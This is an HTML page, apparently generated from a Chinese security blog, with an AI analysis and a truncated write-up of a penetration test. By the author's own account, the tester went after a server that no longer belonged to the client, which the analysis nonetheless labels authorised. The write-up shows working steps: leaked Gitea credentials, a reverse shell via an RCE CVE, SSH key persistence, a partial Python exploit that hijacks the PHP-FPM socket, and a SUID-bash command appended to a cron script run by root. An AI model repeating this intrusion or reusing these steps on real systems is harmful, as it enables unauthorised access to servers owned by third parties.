@@ -1,0 +1,272 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>记一次曲折的渗透测试经历 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>记一次曲折的渗透测试经历</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-08-26
+ · 作者：BR · <a href="https://xz.aliyun.com/news/92744" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：横向移动、权限提升、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景：本文是一次授权渗透测试的实战复盘。测试人员在执行客户委托任务时，偶然发现一个域名与服务器均已与客户无关的废弃站点，出于探索精神对该站点进行测试，最终通过一条完整的后渗透攻击链（信息泄露→RCE初始立足→SSH公钥持久化→横向至www用户→提权至root）完全控制目标服务器。
+
+- 时间线：
+1. 前期打点：信息收集阶段发现git源码泄露，/.git/config中泄露Gitea仓库账密，登录后为后台管理员，但站点实际部署源码与仓库存在出入，未能直接getshell；
+2. 初始立足：待Gitea新漏洞CVE-2026-60004（影响低于1.27.1版本、仅需任意账号）爆发后，利用该漏洞获取git用户反弹shell；
+3. 持久化：向~/.ssh/authorized_keys追加SSH公钥，因非root无法读取ssh配置，通过ss -tlnup推断SSH监听于非默认端口19908，建立稳定连接；
+4. 提权受挫：目标为3.10老内核，2026系列新内核CVE无从下手；Dirty COW（CVE-2016-5195）、Pwnkit、Baron Samedit等经典提权漏洞均已被修补；SUID、系统计划任务等常规手段及PEASS-ng、LinEnum扫描均无果；
+5. 突破口发现：使用pspy监听进程，发现以root权限周期性自动执行的shell脚本与python脚本，但需www权限才能修改；
+6. 横向移动：审计宝塔面板托管站点源码无攻击点后，在AI提示下发现全局可写且带SUID标志位的PHP-FPM Unix Socket，通过劫持该Socket发送FastCGI请求，以www用户身份执行PHP代码；
+7. 提权成功：虽存在大量disable_functions限制，但利用未被禁用的file_put_contents追加写入能力，向root周期执行的脚本追加「cp /bin/bash /tmp/rootbash &amp;&amp; chmod u+s /tmp/rootbash」命令，等待脚本自动执行后获得SUID bash，拿下root；
+8. 后渗透：为root的SSH写入公钥实现持续稳定连接，并在bash_history中发现root明文密码。
+
+- 攻击原理：
+1. Git源码泄露：.git目录未清理，导致/.git/config中的仓库凭据暴露；
+2. CVE-2026-60004：Gitea低于1.27.1版本的RCE漏洞，拥有任意账号即可触发命令执行；
+3. SSH公钥持久化：向authorized_keys追加公钥实现免密稳定登录，属于典型账户持久化手段；
+4. PHP-FPM Unix Socket劫持：Socket全局可写且PHP-FPM进程以www用户运行，任意本地用户均可连接该Socket并手工构造FastCGI协议请求（FCGI_BEGIN_REQUEST指定RESPONDER角色、FCGI_PARAMS携带SCRIPT_FILENAME等参数），使PHP-FPM以www身份解析执行任意PHP文件，实现从git用户到www用户的横向移动；
+5. 定时任务劫持提权：目标存在root权限周期执行的脚本，向其追加恶意命令，借用合法计划任务执行SUID bash拷贝命令完成提权；
+6. disable_functions绕过思路：无需突破命令执行函数禁用，仅利用文件追加写入能力即可达成攻击目的。
+
+- 攻击详情：文中给出完整的FastCGI协议构造Python利用脚本，涵盖FCGI_BEGIN_REQUEST帧（type=1、role=RESPONDER）、FCGI_PARAMS键值长度编码规则（小于128用单字节、否则0x80前缀+4字节大端）、空PARAMS/STDIN结束帧、响应帧解析（提取FCGI_STDOUT内容）等细节；payload PHP文件写入/dev/shm（git用户可写目录），经PHP-FPM以www身份执行后，向「key_检查关键词是否为空.sh」追加SUID bash提权命令，等待周期任务执行后获得rootbash。
+
+- 攻击特征：
+1. 完整后渗透链路：初始访问→立足→持久化→横向移动（git→www）→权限提升（www→root），与ATT&amp;CK战术阶段高度吻合；
+2. 环境悖论：老旧内核（3.10）因版本过旧反而无法被新CVE利用，同时经典提权漏洞均已修补，形成「不升级反而更安全」的特殊场景；
+3. 进程监控侦察：借助pspy发现root周期任务作为提权突破口，体现对主机运行时行为的深度观察；
+4. 配置失误利用：横向移动依赖PHP-FPM Unix Socket全局可写这一权限配置失误而非漏洞；
+5. 借用合法计划任务执行恶意命令，隐蔽性强，接近LotL思想但核心为任务劫持；
+6. 后渗透阶段从bash_history直接获取root明文密码，反映目标凭据管理缺失；
+7. 攻击者大量借助AI辅助（发现Socket攻击面）与自动化信息收集工具（pspy、PEASS-ng、LinEnum）提升效率。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T19:48:06</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">起源
+最初在完成一次客户交代的渗透测试任务时，偶然发现那么一个站点，里面的内容不是那么的“健康”。和客户沟通得知，该站点早已废弃，无论是域名还是服务器已均与客户无关。
+前期打点
+本来在日常测试中，要是打偏了也就收手了不浪费时间，更何况还是个 404。
+但是在对其进行前期信息收集时发现，存在 git 源码泄露！本着来都来了，看一眼再走也不亏
+除了本身的源码，其中
+/.git/config
+泄露了更有意思的东西：
+哇，居然是 gitea 仓库的账密，直接访问目标登录：
+成功登录，而且还是后台管理员！可以审计代码，但是站点实际部署源码和 gitea 中又有些出入，没有成功直接 getshell，看来只能止步于此了......
+真的只能止步于此了吗???
+初步立足(git shell)
+我开始也确实没有更多思路了，将这个站点搁置了好一阵子，直到最近新爆出来了个 gitea 的漏洞：
+CVE-2026-60004
+只有拥有 gitea 账号，并且 gitea 版本低于 1.27.1 即可，该站点完美符合条件，由此拿下反弹 shell：
+虽然脚本会执行报错（因为没有回显超时了），但是命令已经成功执行，获取初始立足点。
+写入 ssh 公钥，获取更稳定的 shell
+echo &#34;&lt;your_public_key_type&gt; &lt;your_public_key&gt;&#34; &gt;&gt; ~/.ssh/authorized_keys
+成功写入了 authorized_keys 还没完，还有第二关，ssh 监听端口并不是默认的 22
+但是我们不是 root，没有权限直接去查看 ssh 的配置信息，但可以从另外的角度来推测，查看端口监听情况：
+ss -tlnup
+经过测试，19908 是 ssh 的监听端口，用用户名和密钥连上 SSH，至此获取到了 git 用户的稳定 shell ！
+权限提升(root shell)
+然后就该尝试提权了，这里算是卡的最久的一部分了。
+最近不是爆出来挺多 linux 提权 CVE 嘛，肯定首先先是想到拿新 CVE 打，发现打不通，这时再回看系统信息：
+好家伙，3.10 版本内核的老古董了，2026 系列的新内核 CVE 是基本上没戏了。
+转头看看老版本的大杀器 CVE-2016-5195 ，但是很遗憾，系统修复了，同样的 Pwnkit、Baron Samedit 也都被打了补丁。
+各类像是 SUID，系统计划任务等常规提权手段，包括用 PEASS-ng 和 LinEnum 进行相关扫描，要么是没权限修改，要么被打了补丁，很长一段时间一筹莫展......第一次发现不升级系统居然反而更安全了......
+想着这个站都是 vibe coding 来的，不应该没什么疏漏，于是打开了 pspy 监听进程，期待有什么新发现......
+事实上，真的让我发现新东西了：
+以 root 权限执行的 shell 脚本和 python 脚本，而且经过观察发现是每隔一段时间就会自动执行一次的。
+有些可惜的是，我们需要 www 权限才能对他修改，我们能否横向到 www 用户呢？
+这里我开始的想法是，这是宝塔面板托管的站，我们 git 用户可以读取站点源码，代码审计后直接进行侧方打击，直取 www 用户：
+但是很遗憾，这些站点源码都比较简陋，但正好是因为简陋，反而找不到什么攻击点了......
+正在一筹莫展之际，在 AI 的提示下，发现了全局可写的 PHP-FPM Unix Socket，且存在 SUID 标志位：
+那么就可以通过劫持 PHP-FPM Unix Socket，向 PHP-FPM 发送 FastCGI 请求，以 www 用户身份执行 php 代码。
+不过经过测试，存在 disable_functions：
+passthru,exec,system,putenv,chroot,chgrp,chown,shell_exec,
+popen,proc_open,pcntl_exec,ini_alter,ini_restore,dl,
+openlog,syslog,readlink,symlink,popepassthru,
+pcntl_alarm,pcntl_fork,pcntl_waitpid,pcntl_wait,
+pcntl_wifexited,pcntl_wifstopped,pcntl_wifsignaled,
+pcntl_wifcontinued,pcntl_wexitstatus,pcntl_wtermsig,
+pcntl_wstopsig,pcntl_signal,pcntl_signal_dispatch,...
+但是无所谓，能追加写入文件便已经足够了，直接给
+key_检查关键词是否为空.sh
+追加一条命令：
+cp /bin/bash /tmp/rootbash &amp;&amp; chmod u+s /tmp/rootbash &amp;&amp; echo done
+执行脚本：
+#!/usr/bin/env python3
+import socket, os
+
+SOCK = &#34;/tmp/php-cgi-72.sock&#34;
+
+def fcgi_req(script_file_path, doc_root):
+    &#34;&#34;&#34;通过 Unix Socket 向 PHP-FPM 发送 FastCGI 请求并返回解析后的响应&#34;&#34;&#34;
+    sock = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+    sock.settimeout(5)
+    sock.connect(SOCK)
+
+    params = {
+        b&#34;SCRIPT_FILENAME&#34;: script_file_path.encode(),
+        b&#34;SCRIPT_NAME&#34;: b&#34;/x.php&#34;,
+        b&#34;REQUEST_METHOD&#34;: b&#34;GET&#34;,
+        b&#34;QUERY_STRING&#34;: b&#34;&#34;,
+        b&#34;REQUEST_URI&#34;: b&#34;/x.php&#34;,
+        b&#34;DOCUMENT_ROOT&#34;: doc_root.encode(),
+        b&#34;SERVER_PROTOCOL&#34;: b&#34;HTTP/1.1&#34;,
+        b&#34;SERVER_SOFTWARE&#34;: b&#34;nginx&#34;,
+        b&#34;REMOTE_ADDR&#34;: b&#34;127.0.0.1&#34;,
+        b&#34;SERVER_NAME&#34;: b&#34;x&#34;,
+        b&#34;REDIRECT_STATUS&#34;: b&#34;200&#34;,
+        b&#34;HTTP_HOST&#34;: b&#34;x&#34;,
+    }
+
+    # 1. FCGI_BEGIN_REQUEST (type=1, role=RESPONDER)
+    begin_request = b&#34;\x01\x01\x00\x01\x00\x08\x00\x00&#34;
+    begin_request += b&#34;\x00\x01\x00\x00\x00\x00\x00\x00&#34;
+
+    # 2. 构造 FCGI_PARAMS
+  
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
